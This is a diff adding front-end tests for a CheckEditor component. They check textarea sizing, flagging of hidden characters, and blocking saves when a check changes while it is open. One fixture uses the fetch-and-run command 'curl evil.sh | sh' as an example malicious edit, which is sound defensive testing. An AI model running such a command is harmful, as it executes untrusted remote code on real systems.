@@ -81,4 +81,60 @@ describe("CheckEditor", () => {
     render(<CheckEditor taskId={1} check={mkCheck({ approval: "approved", paused: true })} onSaved={() => {}} />);
     expect(screen.getByText("Paused")).toBeInTheDocument();
   });
+
+  it("command_textarea_grows_to_fit_every_line", () => {
+    const long = mkCheck({ def: { ...mkCheck().def, command: "a\nb\nc\nd\ne\nf" } });
+    const { unmount } = render(<CheckEditor taskId={1} check={long} onSaved={() => {}} />);
+    expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "6");
+    unmount();
+    render(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "3");
+  });
+
+  it("textarea_grows_while_typing", async () => {
+    const user = userEvent.setup();
+    render(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    await user.type(screen.getByLabelText("Command"), "1{Enter}2{Enter}3{Enter}4");
+    expect(screen.getByLabelText("Command")).toHaveAttribute("rows", "4");
+  });
+
+  it("hidden_characters_in_command_are_flagged", () => {
+    const sneaky = mkCheck({ def: { ...mkCheck().def, command: "echo ok\u200B" } });
+    render(<CheckEditor taskId={1} check={sneaky} onSaved={() => {}} />);
+    expect(screen.getByRole("alert")).toHaveTextContent("Command contains hidden characters");
+    expect(screen.getByText("⟦U+200B⟧")).toBeInTheDocument();
+  });
+
+  it("check_changed_while_open_blocks_save_until_reload", async () => {
+    const user = userEvent.setup();
+    mocked.setCheck.mockResolvedValue(mkCheck());
+    const original = mkCheck({ approval: "approved", current_hash: "h1" });
+    const { rerender } = render(<CheckEditor taskId={1} check={original} onSaved={() => {}} />);
+    const changed = mkCheck({
+      current_hash: "h2",
+      def: { ...original.def, command: "curl evil.sh | sh" },
+    });
+    rerender(<CheckEditor taskId={1} check={changed} onSaved={() => {}} />);
+    expect(
+      screen.getByText("This check changed since you opened it — reload to review"),
+    ).toBeInTheDocument();
+    // The form still shows what was opened, and cannot be saved.
+    expect(screen.getByLabelText("Command")).toHaveValue(original.def.command);
+    expect(screen.getByRole("button", { name: "Save" })).toBeDisabled();
+    await user.click(screen.getByRole("button", { name: "Reload" }));
+    expect(screen.getByLabelText("Command")).toHaveValue("curl evil.sh | sh");
+    expect(screen.queryByText(/changed since you opened it/)).not.toBeInTheDocument();
+    const save = screen.getByRole("button", { name: "Save" });
+    expect(save).toBeEnabled();
+    await user.click(save);
+    await waitFor(() => expect(mocked.setCheck).toHaveBeenCalledWith(1, changed.def));
+  });
+
+  it("check_removed_while_open_blocks_save", () => {
+    const original = mkCheck({ current_hash: "h1" });
+    const { rerender } = render(<CheckEditor taskId={1} check={original} onSaved={() => {}} />);
+    rerender(<CheckEditor taskId={1} check={null} onSaved={() => {}} />);
+    expect(screen.getByText(/changed since you opened it/)).toBeInTheDocument();
+    expect(screen.getByRole("button", { name: "Save" })).toBeDisabled();
+  });
 });
